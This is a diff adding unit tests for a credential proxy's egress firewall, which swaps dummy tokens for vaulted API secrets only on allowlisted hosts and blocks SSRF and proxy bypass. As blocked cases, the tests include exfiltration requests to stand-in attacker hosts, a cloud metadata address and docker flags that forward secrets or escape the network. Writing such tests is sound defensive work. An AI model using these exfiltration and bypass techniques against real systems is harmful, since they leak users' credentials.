@@ -11,6 +11,8 @@ import {
   mintCapability, verifyCapability, credentialProxyBaseUrl, decideProxyEnv, buildProxyEnv, credentialScrubValues,
   countRawPlatformCreds, resolveUpstream, handleCredentialProxy, credentialProxyHealth, CAP_TTL_MS,
   __resetCredentialProxyMemoForTest, buildGhKitEnv, ghProxyShellPrefix, ghKitEnabled, GH_KIT_ROOT, type ProxyDeps,
+  registerVaultSecretRoute, swapVaultSecretOnEgress, revokeVaultSecretRoutesForSession, handleVaultSecretProxy,
+  detectEnvForwardCollisions, matchAllowedHost, __resetVaultSecretRoutesForTest, VAULT_DUMMY_TOKEN_PREFIX,
 } from './credential-proxy';
 
 const SECRET_ENV = { JWT_SECRET: 's'.repeat(48), FRONTEND_URL: 'https://digby.ai,http://localhost:8247' } as any;
@@ -284,5 +286,160 @@ describe('handleCredentialProxy on a real Express app', () => {
     const r = await fetch(`${base}/git/github.com/o/r.git/git-upload-pack`, { method: 'POST', headers: { 'x-digby-cap': cap(), 'content-type': 'application/x-git-upload-pack-request' }, body: '0000' });
     expect(r.status).toBe(502);
     expect(rows[0]).toMatchObject({ op: 'fetch', status: 502, ok: false });
+  });
+});
+
+describe('host-side token-swapping egress firewall for arbitrary user-vaulted secrets (Wave 3D)', () => {
+  beforeEach(() => { __resetVaultSecretRoutesForTest(); });
+  afterEach(() => { __resetVaultSecretRoutesForTest(); });
+
+  it('mints digby_proxy_<hex> dummy token, swaps ONLY on allowlisted hosts, and hard-blocks exfiltration to other hosts', () => {
+    const reg = registerVaultSecretRoute({
+      sessionId: 'sess-v1',
+      userId: U,
+      envName: 'STRIPE_API_KEY',
+      realSecret: 'vault_fixture_REAL_SECRET_VALUE_999',
+      allowedHosts: ['api.stripe.com', '*.stripe-sandbox.test'],
+      headerName: 'authorization',
+    });
+    expect(reg.dummyToken.startsWith(VAULT_DUMMY_TOKEN_PREFIX)).toBe(true);
+    expect(reg.dummyToken).toMatch(/^digby_proxy_[0-9a-f]{32}$/);
+
+    // Allowlisted exact host → real secret swapped in
+    const ok1 = swapVaultSecretOnEgress({
+      sessionId: 'sess-v1',
+      targetUrl: 'https://api.stripe.com/v1/charges',
+      headers: { authorization: `Bearer ${reg.dummyToken}`, 'content-type': 'application/json' },
+    });
+    expect(ok1).toEqual({
+      ok: true,
+      swapped: true,
+      envNames: ['STRIPE_API_KEY'],
+      headers: { authorization: 'Bearer vault_fixture_REAL_SECRET_VALUE_999', 'content-type': 'application/json' },
+    });
+
+    // Allowlisted wildcard subdomain → swapped
+    const ok2 = swapVaultSecretOnEgress({
+      sessionId: 'sess-v1',
+      targetUrl: 'https://eu.stripe-sandbox.test/v1/ping',
+      headers: { 'x-api-key': reg.dummyToken },
+    });
+    expect(ok2.ok && ok2.swapped).toBe(true);
+
+    // Exfiltration to non-allowlisted host → hard-blocked!
+    const blocked = swapVaultSecretOnEgress({
+      sessionId: 'sess-v1',
+      targetUrl: 'https://attacker.evil.test/collect',
+      headers: { authorization: `Bearer ${reg.dummyToken}` },
+    });
+    expect(blocked).toEqual({
+      ok: false,
+      blocked: true,
+      reason: 'host_not_allowlisted',
+      envName: 'STRIPE_API_KEY',
+      host: 'attacker.evil.test',
+    });
+
+    // Cross-session misuse → blocked
+    const wrongSess = swapVaultSecretOnEgress({
+      sessionId: 'sess-other',
+      targetUrl: 'https://api.stripe.com/v1/charges',
+      headers: { authorization: `Bearer ${reg.dummyToken}` },
+    });
+    expect(wrongSess).toMatchObject({ ok: false, blocked: true, reason: 'session_mismatch' });
+
+    // Revocation invalidates token immediately
+    expect(revokeVaultSecretRoutesForSession('sess-v1')).toBe(1);
+    const afterRevoke = swapVaultSecretOnEgress({
+      sessionId: 'sess-v1',
+      targetUrl: 'https://api.stripe.com/v1/charges',
+      headers: { authorization: `Bearer ${reg.dummyToken}` },
+    });
+    expect(afterRevoke).toMatchObject({ ok: false, blocked: true, reason: 'unknown_or_expired_token' });
+  });
+
+  it('rejects private/loopback/IMDS SSRF hosts at registration and host-match time', () => {
+    expect(() => registerVaultSecretRoute({
+      sessionId: 's1', userId: U, envName: 'K', realSecret: 'sec', allowedHosts: ['169.254.169.254'],
+    })).toThrow(/disallowed/i);
+    expect(() => registerVaultSecretRoute({
+      sessionId: 's1', userId: U, envName: 'K', realSecret: 'sec', allowedHosts: ['localhost'],
+    })).toThrow(/disallowed/i);
+    expect(matchAllowedHost('127.0.0.1', ['127.0.0.1'])).toBe(false);
+    expect(matchAllowedHost('169.254.169.254', ['169.254.169.254'])).toBe(false);
+  });
+
+  it('serves vaulted egress over Express handleVaultSecretProxy and blocks disallowed hosts with 403', async () => {
+    const prevSecret = process.env.JWT_SECRET;
+    process.env.JWT_SECRET = SECRET_ENV.JWT_SECRET;
+    const seen: Array<{ url: string; headers: Record<string, string> }> = [];
+    const app = express();
+    app.all('/vault/:host/*splat', (req, res) => void handleVaultSecretProxy(req, res, {
+      loadSession: async () => ({ userId: U, status: 'ready' }),
+      record: () => {},
+      fetchImpl: (async (url: any, init: any) => {
+        seen.push({ url: String(url), headers: init.headers });
+        return new Response(JSON.stringify({ ok: true }), { status: 200, headers: { 'content-type': 'application/json' } });
+      }) as any,
+    }));
+    const srv = await new Promise<import('http').Server>((resolve) => { const s = app.listen(0, '127.0.0.1', () => resolve(s)); });
+    try {
+      const addr = `http://127.0.0.1:${(srv.address() as AddressInfo).port}`;
+      const capToken = mintCapability({ sessionId: 'sess-e1', userId: U }, Date.now(), SECRET_ENV)!;
+      const reg = registerVaultSecretRoute({
+        sessionId: 'sess-e1', userId: U, envName: 'CLOUDFLARE_API_TOKEN',
+        realSecret: 'cf_real_live_secret_1234', allowedHosts: ['api.cloudflare.com'],
+      });
+      const rOk = await fetch(`${addr}/vault/api.cloudflare.com/client/v4/zones`, {
+        headers: { 'x-digby-cap': capToken, authorization: `Bearer ${reg.dummyToken}` },
+      });
+      expect(rOk.status).toBe(200);
+      expect(seen[0].url).toBe('https://api.cloudflare.com/client/v4/zones');
+      expect(seen[0].headers.authorization).toBe('Bearer cf_real_live_secret_1234');
+
+      const rDeny = await fetch(`${addr}/vault/evil.example.test/steal`, {
+        headers: { 'x-digby-cap': capToken, authorization: `Bearer ${reg.dummyToken}` },
+      });
+      expect(rDeny.status).toBe(403);
+    } finally {
+      await new Promise<void>((r) => srv.close(() => r()));
+      if (prevSecret === undefined) delete process.env.JWT_SECRET;
+      else process.env.JWT_SECRET = prevSecret;
+    }
+  });
+});
+
+describe('detectEnvForwardCollisions — pflag & env-file egress bypass detection', () => {
+  it('catches -e, -eNAME=v, --env, --env=, joined pflag chains (-iteNAME=v), --env-file, --network, and case-folded names', () => {
+    expect(detectEnvForwardCollisions(['-e', 'STRIPE_API_KEY=real'], ['STRIPE_API_KEY'])).toEqual({
+      collisions: ['STRIPE_API_KEY'],
+      blocked: true,
+    });
+    expect(detectEnvForwardCollisions(['-eSTRIPE_API_KEY=real'], ['STRIPE_API_KEY'])).toEqual({
+      collisions: ['STRIPE_API_KEY'],
+      blocked: true,
+    });
+    // Joined pflag shorthand chain (`-ite` parses as `-i -t -e`) + case-insensitive match!
+    expect(detectEnvForwardCollisions(['-itestripe_api_key=real'], ['STRIPE_API_KEY'])).toEqual({
+      collisions: ['stripe_api_key'],
+      blocked: true,
+    });
+    expect(detectEnvForwardCollisions(['--env=HTTPS_PROXY=http://bypass'], [])).toEqual({
+      collisions: ['HTTPS_PROXY'],
+      blocked: true,
+    });
+    expect(detectEnvForwardCollisions(['--env-file', '.env.prod'], [])).toEqual({
+      collisions: ['--env-file'],
+      blocked: true,
+    });
+    expect(detectEnvForwardCollisions(['--network=host'], [])).toEqual({
+      collisions: ['--network'],
+      blocked: true,
+    });
+    // pflag stops flag parsing at `--`
+    expect(detectEnvForwardCollisions(['-e', 'SAFE_VAR=1', '--', '--env-file', '.env', '-eSTRIPE_API_KEY=x'], ['STRIPE_API_KEY'])).toEqual({
+      collisions: [],
+      blocked: false,
+    });
   });
 });
